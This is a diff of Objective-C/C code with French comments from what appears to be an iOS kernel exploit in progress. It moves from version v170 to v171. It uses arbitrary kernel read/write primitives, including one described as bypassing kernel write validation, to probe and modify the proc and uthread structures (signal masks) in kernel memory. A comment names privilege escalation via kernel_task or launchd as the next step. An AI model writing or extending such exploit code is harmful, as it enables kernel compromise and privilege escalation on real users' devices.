@@ -1784,7 +1784,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v170 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v171 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -1860,84 +1860,65 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S8 (v170): quelle primitive d'ecriture atteint un champ du tas ? =====
+        // ===== S9 (v171): F2-B atteint-il aussi le uthread ? =====
         //
-        // v169 : krw_kwritebuf(proc+0x550) renvoie -4 (PrimitiveFailed) et la
-        // valeur ne change pas.  Le chemin du fork utilise krw_kwritebuf : il est
-        // mort tel quel.  On teste ici les quatre autres primitives.
+        // v170 a etabli que krw_kwrite64_f2b ecrit et restaure un champ vivant
+        // du PROC (p_sigcatch), alors que la famille « zero + max »
+        // (kwritebuf, kwrite64_exact) refuse ou fait paniquer le noyau.  Le fork
+        // ecrit aussi dans le uthread : on verifie que F2-B y arrive.
         //
-        // krw.h:106 -- « F2-B arbitrary 64-bit store.  Bypasses H18 target
-        // validation -- can write to heap addresses that write64_exact/kmax64
-        // cannot reach. »  F2-B est disponible : notre bloc B1b ne tourne que si
-        // krw_is_f2b_available() est vrai.
+        // Cible : le qword a uthread+0xf8, qui contient uu_sigmask a +0xfc
+        // (confirme en v167).  On arme le bit 12 du demi-mot haut, soit le
+        // signal 13 (SIGPIPE) bloque sur notre thread : sans effet tant qu'on
+        // n'ecrit pas dans un tube casse, et on restaure aussitot.
         //
-        // Cible : p_sigcatch = proc+0x550, dans NOTRE proc.  On arme le bit 30
-        // (SIGUSR2) avec chaque primitive, on relit, et on restaure aussitot.
-        // kmax64 ne peut pas effacer un bit : la restauration passe donc par
-        // krw_kwrite64_f2b, qui est teste en premier.
-        //
-        // KRW_SIGEXP=0 : lectures seules, aucune ecriture -- run temoin.
+        // AUCUNE autre primitive d'ecriture n'est utilisee : F2-B uniquement.
         {
+            uint64_t myUthread = thread + 0x5d0;
+            uint64_t addr = myUthread + 0xf8;
             uint64_t base = 0;
-            if (!safe(p + 0x550) ||
-                krw_kreadbuf(p + 0x550, &base, sizeof(base)) != KRWStatusOK) {
-                [self writeRunLog:@"S8 ABORT proc+0x550 illisible"];
+            if (!safe(addr) ||
+                krw_kreadbuf(addr, &base, sizeof(base)) != KRWStatusOK) {
+                [self writeRunLog:@"S9 ABORT uthread+0xf8 illisible"];
                 goto b1b_done;
             }
             b1bOps++;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S8_BASE proc+0x550=%#llx f2b=%d ops=%d",
-                base, krw_is_f2b_available() ? 1 : 0, b1bOps]];
+                @"S9_READ uthread+0xf8=%#llx uu_sigmask=%#x ops=%d",
+                base, (uint32_t)(base >> 32), b1bOps]];
 
             if (sigExp) {
-                uint64_t armed = base | 0x40000000ULL;
-                struct { const char *name; int (*fn)(uint64_t, uint64_t); } t[] = {
-                    {"kwrite64_f2b",      krw_kwrite64_f2b},
-                    {"kwrite64_exact",    krw_kwrite64_exact},
-                    {"kwrite64_observed", krw_kwrite64_observed},
-                    {"kmax64",            krw_kmax64},
-                };
+                uint64_t armed = base | (0x1000ULL << 32);
+                int w = krw_kwrite64_f2b(addr, armed);
+                b1bOps++;
+                uint64_t back = 0;
+                int r = krw_kreadbuf(addr, &back, sizeof(back));
+                b1bOps++;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S9_TRY f2b w=%d r=%d qword=%#llx bit12=%d "
+                    @"attendu=%#llx ops=%d",
+                    w, r, back, (back & (0x1000ULL << 32)) ? 1 : 0,
+                    armed, b1bOps]];
 
-                for (unsigned i = 0; i < 4 && b1bOps < B1B_BUDGET - 12; i++) {
-                    int w = t[i].fn(p + 0x550, armed);
-                    b1bOps++;
-                    uint64_t back = 0;
-                    int r = krw_kreadbuf(p + 0x550, &back, sizeof(back));
-                    b1bOps++;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S8_TRY %s w=%d r=%d qword=%#llx bit30=%d ops=%d",
-                        t[i].name, w, r, back,
-                        (back & 0x40000000ULL) ? 1 : 0, b1bOps]];
-
-                    if (back != base) {
-                        int w2 = krw_kwrite64_f2b(p + 0x550, base);
-                        b1bOps++;
-                        uint64_t back2 = 0;
-                        krw_kreadbuf(p + 0x550, &back2, sizeof(back2));
-                        b1bOps++;
-                        [self writeRunLog:[NSString stringWithFormat:
-                            @"S8_RESET %s via_f2b w=%d qword=%#llx "
-                            @"identique=%d ops=%d",
-                            t[i].name, w2, back2, (back2 == base) ? 1 : 0,
-                            b1bOps]];
-                    }
-                }
+                int w2 = krw_kwrite64_f2b(addr, base);
+                b1bOps++;
+                uint64_t back2 = 0;
+                int r2 = krw_kreadbuf(addr, &back2, sizeof(back2));
+                b1bOps++;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S9_RESET f2b w=%d r=%d qword=%#llx identique=%d ops=%d",
+                    w2, r2, back2, (back2 == base) ? 1 : 0, b1bOps]];
             }
-
-            uint64_t finalValue = 0;
-            krw_kreadbuf(p + 0x550, &finalValue, sizeof(finalValue));
-            b1bOps++;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S8_RESULT exp=%ld final=%#llx identique=%d ops=%d budget=%d",
-                sigExp, finalValue, (finalValue == base) ? 1 : 0, b1bOps,
-                B1B_BUDGET]];
+                @"S9_RESULT exp=%ld ops=%d budget=%d",
+                sigExp, b1bOps, B1B_BUDGET]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v170: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v171: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
